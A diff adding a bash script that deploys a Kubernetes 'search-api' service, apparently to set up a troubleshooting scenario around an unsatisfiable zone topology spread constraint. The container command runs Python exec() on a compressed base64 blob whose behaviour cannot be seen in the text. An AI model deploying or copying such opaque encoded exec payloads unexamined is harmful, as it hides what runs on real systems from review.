@@ -1,0 +1,113 @@
+#!/usr/bin/env bash
+# Copyright 2026 Google LLC
+#
+# Licensed under the Apache License, Version 2.0 (the "License");
+# you may not use this file except in compliance with the License.
+# You may obtain a copy of the License at
+#
+#     http://www.apache.org/licenses/LICENSE-2.0
+#
+# Unless required by applicable law or agreed to in writing, software
+# distributed under the License is distributed on an "AS IS" BASIS,
+# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
+# See the License for the specific language governing permissions and
+# limitations under the License.
+
+set -euo pipefail
+
+# Revision 2 of search-api adds a zone topology spread constraint keyed on
+# topology.kubernetes.io/zone, a label no node in this cluster carries.
+
+deploy() {
+  local spread=$1 ranker=$2
+  cat <<EOF
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: search-api
+  namespace: search
+  labels:
+    app: search-api
+spec:
+  replicas: 2
+  selector:
+    matchLabels:
+      app: search-api
+  template:
+    metadata:
+      labels:
+        app: search-api
+    spec:
+${spread}
+      terminationGracePeriodSeconds: 10
+      containers:
+      - name: api
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNqlVl1v2kgUffevGM0KaRw5Bqo8JEholXbZEqlJEHhX220qa4rH9hR77J0ZQynyf997bSslCSlIBQkH5txz7ufcyLwstCVfTaE8UhiPmC18WJkLR7ZHRiaKZ0778NsH674tbt4Hk/mtRzKef4k4OeMjIPFD8U1aNnBdJ9ZFTlJrS98IvRaadKRvuRHTIJjNxX+VMHbKVZQJ7ZEg1YJHUiV4uGhMHOfu+nZCxkgs1FrqQvmJsIxez2YhHlGPUGSXS0FdZ3q/CA6AP9wsgsldiKeIH/jNG/Cz+znipbLsuQ0eIfhycAlIgM4nf978c4B8dh1Mw/YU8X2g/XsyX9zc373idneK4GHnh+NEIiZZkbBMrEXmkdwkHjk7W23ckUPgJb5ZzYGPEup/LaRiMd2t6vFuXVMSF5qsPLKGMMhq40srcsPAY7SzBoywoL6xOsY/GO19PO/l570o6E1HvdtRb/EvbYvuJ3mD6GxLjXkBIWtq0vg13jWPGt0bP9AdPOoHSnaNdzX1NYjIkrkeibPKpONAVwKDW2bcGDJlhwvfhdhlIMyFMTwRzIgshhzw7rjxCGicR3BohIo62LKIhEe+FNF2Dx5xiznD9vajKi8NawBQEYQz9xGIHD6yhVqYslBGMEQcAqTQoUIz+q5QVih7HmxLgZXkZZnJJbeyUH0UpKcYfxAqsSmYQ96g8oqhx677zPSHpXnu8yaWmfA3Gmre2v7ITlSE7ydBk579DEI+GsuS29Q34DM05e/U/TT4/IiRMcCglxjtg2xm0+9NX+Nsbr/TPTJ8aWErrVrOtiBvBgOP7Kix3FaGjggtVrR299lVYQncCZZrazbSpqydnqPMF4MLZBZaFxqJkScuKhWhfxgQ/Fg+lXoiQ/vrYV9zK0z/5DBKLlGrhN5uk9UHsaH76Xz4GUSRDE5hjC8v3hxThnnCS+pE4WWlNTTqFgP9a/FH02M5BGtR78q/ujomF3No5tPl+DIVEXDjzIJWaw1SR8MygutlerJQKi3yvkgXGcPt1s8F3CBLADwh6wY5pr+R4ONsQmDYwqokCa8S8aDab7tdtwbwYsLNADdTXZPhg6IvB/6VoQcXX8O8NvcW7r5+mXG5P/G/OPVHJv8n0/+yAs7xQe2254hg1iAkWLsGrjH4odtUNd7huJyoVHHRbFzsAVjUGESX9da4sx13lq5j9Boqd2CzM4br2CO4Z2FhTN2nCpk0kKxWgkeRHsMeQoN6tEOLmjbU7T8WIWxAgZSu8z/vrpvL')))"]
+        env:
+        - name: APP_NAME
+          value: search-api
+        - name: APP_VERSION
+          value: "12.1.0"
+        - name: SEARCH_RANKER
+          value: ${ranker}
+        ports:
+        - name: http
+          containerPort: 8080
+        readinessProbe:
+          initialDelaySeconds: 5
+          httpGet:
+            path: /readyz
+            port: http
+          periodSeconds: 5
+        resources:
+          requests:
+            cpu: 20m
+            memory: 48Mi
+          limits:
+            memory: 128Mi
+EOF
+}
+
+kubectl apply --server-side -f - <<'EOF'
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: search
+---
+apiVersion: v1
+kind: Service
+metadata:
+  name: search-api
+  namespace: search
+spec:
+  selector:
+    app: search-api
+  ports:
+  - name: http
+    port: 80
+    targetPort: http
+---
+apiVersion: policy/v1
+kind: PodDisruptionBudget
+metadata:
+  name: search-api
+  namespace: search
+spec:
+  minAvailable: 1
+  selector:
+    matchLabels:
+      app: search-api
+EOF
+
+deploy "" bm25-v1 | kubectl apply --server-side -f -
+kubectl -n search rollout status deploy/search-api --timeout=180s
+
+deploy "      topologySpreadConstraints:
+      - maxSkew: 1
+        topologyKey: topology.kubernetes.io/zone
+        whenUnsatisfiable: DoNotSchedule
+        labelSelector:
+          matchLabels:
+            app: search-api" bm25-v2 | kubectl apply --server-side -f -
